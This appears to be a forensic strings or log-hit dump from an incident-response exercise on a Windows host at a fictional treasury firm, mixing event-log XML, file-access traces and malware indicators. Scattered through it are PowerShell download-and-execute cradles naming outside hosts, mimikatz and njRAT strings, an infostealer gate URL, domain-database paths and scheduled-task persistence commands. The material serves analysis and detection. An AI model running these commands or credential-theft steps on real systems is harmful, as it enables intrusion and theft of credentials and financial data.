+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbgcore.dll"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\procdump64.exe"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbghelp.dll"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump"
+      1 param($arguments="")[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86PDF
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64x64.dll
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm640
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump
+      1 PackageSID\S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672\67
+      1 p":"134409769548805928","DisplayName":"customers_2026-11.csv","Description":"customers_2026-11 (C:\\Users\\Public\\Public Documents\\Mizan Chain\\Treasury\\WorkingCopies-Dec2026\\Exports)","Path":"C:\\Use
+      1 ows\temp2>&1 && certutil -encodehex -fdo
+      1 (oslocationnameComputerNameCSDVersionProductName" /sc minute /mo 5 /tr """ && schtasks /run /tn "schtasks /delete /tn "Local\$myprogram$
+      1 osecweb.ir/js/c "powershell -command IEX(New-Object Net.Webclient).DownloadString('%s/%s')"/c ping 127.0.0.1 && del "%s" >> NULconfig_20.ps1config_40.ps1
+      1  Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>EXPLORER.EXE</Data><Data Name='CommandLine'>"C:\Windows\explorer.exe" "\\fs01\Treasury" </Data><Data Name='CurrentDirectory'>C:\Windows\system32\</Data><Data Name='User'>MIZAN\d.okafor</Data><Data Name='LogonGuid'>{07ee74c2-25e2-6b16-30bc-080000000000}</Data><Data Name='LogonId'>0x8bc30</Data><Da
+      1 objshell.run """%s""", 0, falseschtasks /create /tn "
+      1 	Object Name:		C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopi
+      1 nts\\settlement_batch_2026-11-24.csv","ExtendedProperties":{}},{"UniqueId":"{A3D3CBB7-53C9-4D1E-9F15-910F727804FB}","Kind":"0","IsPinnable":true,"IsRemovable":true,"Timestamp":"134410730173912958","DisplayName":"Partner_portal_access","Description":"Partner_portal_access (C:\\Users\\Public\\Public Documents\\Mizan Chain\\Treasury\\WorkingCopies-Dec2026\\Notes)","Path":"C:\\Users\\Public\\Documents
+      1 n\Treasury\WorkingCopies-Dec2026\Notes
+      1 n\Treasury\
+      1 ntdsutil.exentdsutil couldn't verify the passwordntds database filesntds working directory pathcould not open dit database
+      1 \ntds\ntds.dit\config\sam\config\security\config\system
+      1 ntds.dit
+      1 n..\..\..\..\..\..\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csvLC:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports`
+      1 "notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv" 
+      1 -NoProfile -ExecutionPolicy Bypass -Command "(Invoke-WebRequest -Uri '
+      1 Njrat 0.7www.upload.eeschtasks /create /sc minute /mo 1 /tn Server /tr [ScrollLock]
+      1 Njrat 0.7www.upload.eeschtasks /create /sc min
+      1 net.tcp://{0}:23566/IModuleGetter%USERPROFILE%\AppData\Local\Temp\NetPlatform/C schtasks /create /tn \Defaults\
+      1 ndtpro.xyz/njpowershell -command IEX(New-Object Net.Webclient).DownloadString(ping 127.0.0.1 && del
+      1 n Chain\Treasury\WorkingCopies-Dec2026
+      1 n Chain\Treasury\WorkingCopies-D
+      1 n Chain\Treasury\De
+      1      Name='RuleName'>include</Data><Data Name='UtcTime'>2026-12-07 04:02:46.578</Data><Data Name='ProcessGuid'>{07ee74c2-25f1-6b16-c300-000000000900}</Data><Data Name='ProcessId'>8848</Data><Data Name='Image'>C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Platform\Versions\10.8845.26090.1016-0\containment\SenseNDR.exe</Data><Data Name='User'>NT AUTHORITY\LOCAL SERVICE</Data><
+      1 nable":true,"IsRemovable":true,"Timestamp":"134410387569822984","DisplayName":"SETTLE-20261205-1415.csv","Description":"SETTLE-20261205-1415.csv (\\\\fs01\\Treasury\\Settlements)","Path":"\\\\fs01\\Treasury\\Settlements\\SETTLE-20261205-1415.csv","ExtendedProperties":{}},{"UniqueId":"{D9FD415E-2FB8-41FF-BD5C-618FC0E90101}","Kind":"0","IsPinnable":true,"IsRemovable":true,"Timestamp":"13441003879098
+      1 MSTSCDLLSideLoadingSelect * From Win32_Process Where ProcessID =SELECT CommandLine FROM Win32_Process WHERE ProcessId =
+      1 m><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:55:15.7221880Z'/><EventRecordID>109384</EventRecordID><Correlation/><Execution ProcessID='3828' ThreadID='4884'/><Channel>Microsoft-Windows-Sys
+      1 mp":"134409761488102099","DisplayName":"settlement_batches_2026-11.csv","Description":"settlement_batches_2026-11 (C:\\Users\\Public\\Public Documents\\Mizan Chain\\Treasury\\WorkingCopies-Dec2026\\Exports)","Path":"C:\\Users\\Public\\Documents\\Mizan Chain\\Treasury\\WorkingCopies-Dec2026\\Exports\\settlement_batches_2026-11.csv","ExtendedProperties":{}},{"UniqueId":"{95ED8503-2854-410B-BAF2-39A2
+      1 moviemk.exe
+      1  /mo 5 /tr """ && schtasks
+      1 \Mizan Chain\Treasury\WorkingCopies-Dec2026\Logs\local-export
+      1 \Mizan Chain\Treasury\Wor
+      1 Mizan Chain\Treasury"
+      1 Mizan%20Chain/Treasury/Wor
+      1 /Mizan%20Chain/Treasury/Safeg
+      1 MiniDumpWriteDum
+      1 MiniDumpW
+      1 MiniDumpToMemSharp
+      1 MiniDumpTest1.exe
+      1 MiniDumpTest1
+      1 MiniDumpStarted
+      1 MiniDumpStarte
+      1 MiniDumpProvideDump
+      1 .MiniDumpIOCallback9
+      1 MiniDumpDir
+      1 MiniDumpCreateLiveAllocationProvider
+      1 MiniDumpCompletedWithSuccess
+      1 MiniDumpCompletedWithFailure
+      1 mimikatz-x64.zip
+      1 mimikatz\x3
+      1 mimikatz(powershell) # %slsass memory
+      1 mimikatz p
+      1 mimikatz #mimikatz 
+      1 mimikatz.exe
+      1 mimikatz_dolocal
+      1 mimi.exestderr.pl/mimi/mimikatz.exe
+      1 mimidrv for windows (mimikatzraw command (not implemented yet) : %s
+      1 Microsoft.StartExperiencesApp_1.398.2.0_x64__8wekyb3d8bbweCN=MICROSOFT CORPORATION, O=MICROSOFT CORPORATION, L=REDMOND, S=WASHINGTON, C=USMICROSOFT.STARTEXPERIENCESAPP
+      1 MICROSOFT.STARTEXPERIENCESAPP
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Reports\November_summary.json
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes\Working_notes.txt
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\settlement_batches_2026-11.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\customers_2026-11.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\beneficiaries_2026-11.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Databases\settlement_reconciliation.sqlite
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Databases
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config\reporting-connection.ini
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Config\integration.env
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Backups\Treasury_working_pack_2026-11.zip
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-30.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-29.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-28.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-27.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-26.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-25.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-24.csv
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\Safeguarding_Statement_Nov2026.pdf
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\FX_Rates_Daily_Nov2026.xlsx
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Notes\settlement-review.txt
+      1 Microsoft.PowerShell.Core\FileSystem::C:\Users\Public\Documents\Mizan Chain\Treasury\DecemberWorking-2026\Notes
+      1 ments\Mizan Chain\Treasury\Settlements
+      1 MemoryStreamDownloadString
+      1 M8.03494 1.92369C8.24411 1.40285 8.83006 0.843366 9.5806 1.05196C10.1709 1.21603 10.5544 1.57295 10.7735 2.04843C10.9778 2.49163 11.028 3.0133 11.0375 3.51044C11.0478 4.0452 10.9361 4.68677 10.8047 5.24788C10.7434 5.50942 10.6759 5.76153 10.6099 5.98817H11.9949C13.3298 5.98817 14.29 7.27086 13.9139 8.55163L12.5497 13.1977C12.1555 14.5401 10.7365 15.2977 9.40179 14.8785L4.04591 13.1962C3.45891 13.0
+      1 lprocdump/.
+      1     Log 'rdp-credential-saved' 'TERMSRV/dc01,fs01,web01 as MIZAN\adm.r.cruz (Credential Manager)'
+      1         Log 'rdp-connect' "$h as MIZAN\adm.r.cruz"; $lastRdp = Get-Date
+      1 log mimikatz input/output to file
+      1 local\ransomdoneflagschtasks /create /f /sc onlogon /tn "windowssecurityhealth" /tr "\"schtasks /delete /f /tn "windowssecurityhealth"
+      1 .LoadXml(System.Text.Encoding.UTF8.GetString(System.Convert.FromBase64String(Request[
+      1 l Invoke-WebRequest
+      1 lic\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports
+      1 LC:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports
+      1 \;LanmanRedirector\;T:000000000008bc30\fs01\Treasury
+      1 klock de mimikatz pour Windows
+      1 kiwi\mimikatz
+      1 kelloworld de mimikatz pour Windows
+      1 /k bitsadmin /transfer
+      1 JC:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Notes
+      1 izan Chain\Treasury\WorkingCopies-Dec202
+      1 izan Chain\Treasury\SettlementsDrive=C:
+      1 iwn2ksmk.exe
+      1 ionsWin32_Process
+      1 Invoke-WmiMethod -Class Win32_Process -Name Create "cmd
+      1 Invoke-WebRequest -Uri $u -OutFile $f
+      1 &= Invoke-WebRequest
+      1 in\Treasury\WorkingCopies-Dec2026\Logs
+      1 in\Treasury\WorkingCopies-Dec202
+      1 in\Treasury\WorkingCopies-De
+      1 in\Treasury\Wor
+      1 in\\Treasury\\Settlements\\settlement_batch_2026-11-24.csv","ExtendedProperties":{}},{"UniqueId":"{A3D3CBB7-53C9-4D1E-9F15-910F727804FB}","Kind":"0","IsPinnable":true,"IsRemovable":true,"Timestamp":"134410730173912958","DisplayName":"Partner_portal_access","Description":"Partner_portal_access (C:\\Users\\Public\\Public Documents\\Mizan Chain\\Treasury\\WorkingCopies-Dec2026\\Notes)","Path":"C:\\Us
+      1 in\Treasury\Settlements.
+      1 in\Treasury
+      1 indows\system32\notepad.exe" "C:\Users\Public\Documents\Mizan Chain\Treasury\Settlements\settlement_batch_2026-11-26.csv" 
+      1 inding(Start-Process): name="ArgumentList"; value=""C:\Users\Public\Documents\Mizan Chain\Treasury\WorkingCopies-Dec2026\Exports\transactions_2026-11.csv""
+      1 ice_types.secrets.mimikatz.mimikatzresult
+      1 ic\Documents\MIZANC~1\Treasury\WORKIN~1\Exports
+      1 hwid={0}&os={1}&file={2}&cookie={3}&pswd={4}&credit={5}&autofill={6}&wallets={7}&id={8}&version={9}whoiam.space/gate.phpscreen.jpegpurple\accounts.xmlExodus\exodus.walletrecentservers.xmlsitemanager.xmlselect * from Win32_VideoControllerselect * from Win32_Processorselect * from Win32_DiskDrive
+      1 http://velociraptor-client.agenticir.si
+      1 http://soft.fileshipoo.com/ford/submit_ticket.phpschtasks /create /F  /sc minute /mo 1 /tn "InetlMeFWSreviceManger Folder.exeFolder\Folder.exe
+      1 https://notarat.anouarbekhouche5.workers.dev/downloads/notarat.exeschtasks.exe /create /tn microsoftedgeupdatetaskmachineua /tr "\"local\notarat_
+      1 http://blog.gentilkiwi.com/mimikatzsearc
+      1 HKEY_LOCAL_MACHINE\HARDWARE\DESCRIPTION\SYSTEM\CENTRALPROCESSOR\0[InternetShortcut]{0}URL={1}{0}schtasks /create /sc minute /moSELECT * FROM FirewallProduct
+      1 hain\Treasury\Settlements
+      1 gWin32_Process
+      1 github.com/rclone/rclone
+      1 gentil kiwimimikatzopen the driver mimikatz : \\.\mimikatzunable to communicate with the driver mimikatz
+      1 \\fs01\Treasury\Settlements\settlement_bat
+      1 \\fs01\Treasury\Settlements\
+      1 \\fs01\Treasury\S
+      1 \fs01\Treasuryoad
+      1 ##fs01#Treasury
+      1 "\\fs01\Treasury"
+      1 " "\\fs01\Treasury"
+      1 from MSFT_NetNeighborfrom Win32_NetworkLoginProfilefrom Win32_IP4RouteTablefrom Win32_DCOMApplicationfrom Win32_SystemDriverfrom Win32_Sharefrom Win32_Process
+      1 ::FromBase64String('Yzpc
+      1 ::FromBase64String("Yzpc
+      1 ::FromBase64String('Y21k
+      1 ::FromBase64String("Y21k
+      1 ::FromBase64String('UEs
+      1 ::FromBase64String("UEs
+      1 ::FromBase64String('TVq
+      1 ::FromBase64String("TVq
+      1 ::FromBase64String('SUVY
+      1 ::FromBase64String("SUVY
+      1 ::FromBase64String('SQBuAH
+      1 ::FromBase64String("SQBuAH
+      1 ::FromBase64String('SQBFAF
+      1 ::FromBase64String("SQBFAF
+      1 ::FromBase64String('R2V0
+      1 ::FromBase64String("R2V0
+      1 ::FromBase64String('Qzpc
+      1 ::FromBase64String("Qzpc
+      1 ::FromBase64String('PAA
+      1 ::FromBase64String("PAA
+      1 ::FromBase64String('JAB
+      1 ::FromBase64String("JAB
+      1 ::FromBase64String('IAB
+      1 ::FromBase64String("IAB
+      1 ::FromBase64String('H4sIA
+      1 ::FromBase64String('H4s
+      1 ::FromBase64String("H4s
+      1 ::FromBase64String('dXNpbm
+      1 ::FromBase64String("dXNpbm
+      1 ::FromBase64String('dmFy
+      1 ::FromBase64String("dmFy
+      1 ::FromBase64String('dgBhA
+      1 ::FromBase64String("dgBhA
+      1 ::FromBase64String('cwBhA
+      1 ::FromBase64String("cwBhA
+      1 ::FromBase64String('aWV4
+      1 ::FromBase64String("aWV4
+      1 ::FromBase64String('aQBlA
+      1 ::FromBase64String("aQBlA
+      1 ::FromBase64String(
+      1       foreach ($t in "TERMSRV/$h", "TERMSRV/$h.$dom") { [MizanCred]::Save($t, 'MIZAN\adm.r.cruz', $pw) }
+      1 {f102501f-1505-46a2-af40-9dbecceca0cf}
+      1 {f102501f-15
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:21:11.4957482Z'/><EventRecordID>109975</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:20:51.1045695Z'/><EventRecordID>109911</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:19:57.7564645Z'/><EventRecordID>109862</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:19:57.7564520Z'/><EventRecordID>109861</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:55:11.6375881Z'/><EventRecordID>109378</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:51:08.3075524Z'/><EventRecordID>109326</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:40:10.9514467Z'/><EventRecordID>109046</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:38:08.3886960Z'/><EventRecordID>109039</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:36:07.7213478Z'/><EventRecordID>108918</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:36:07.7213411Z'/><EventRecordID>108917</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>3</EventID><Version>5</Version><Level>4</Level><Task>3</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:36:05.9351382Z'/><EventRecordID>108889</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:46:48.5083616Z'/><EventRecordID>109122</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>1</EventID><Version>5</Version><Level>4</Level><Task>1</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:46:48.3434671Z'/><EventRecordID>109121</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>5152</EventID><Version>1</Version><Level>0</Level><Task>12809</Task><Opcode>0</Opcode><Keywords>0x8010000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:58:36.2110250Z'/><EventRecordID>422334</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4688</EventID><Version>2</Version><Level>0</Level><Task>13312</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:46:48.2889232Z'/><EventRecordID>420862</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4688</EventID><Version>2</Version><Level>0</Level><Task>13312</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:40:45.3499701Z'/><EventRecordID>420224</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:14:30.0050184Z'/><EventRecordID>424286</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:14:30.0049567Z'/><EventRecordID>424285</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:14:30.0048398Z'/><EventRecordID>424284</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:14:30.0047726Z'/><EventRecordID>424283</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:14:30.0044997Z'/><EventRecordID>424282</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:14:30.0043930Z'/><EventRecordID>424281</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:04:04.8482618Z'/><EventRecordID>422983</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:04:04.8481994Z'/><EventRecordID>422982</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:04:04.8480236Z'/><EventRecordID>422980</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:04:04.8477114Z'/><EventRecordID>422979</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:04:04.8476205Z'/><EventRecordID>422978</EventRecor
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T03:57:48.8947975Z'/><EventRecordID>422255</EventRecor
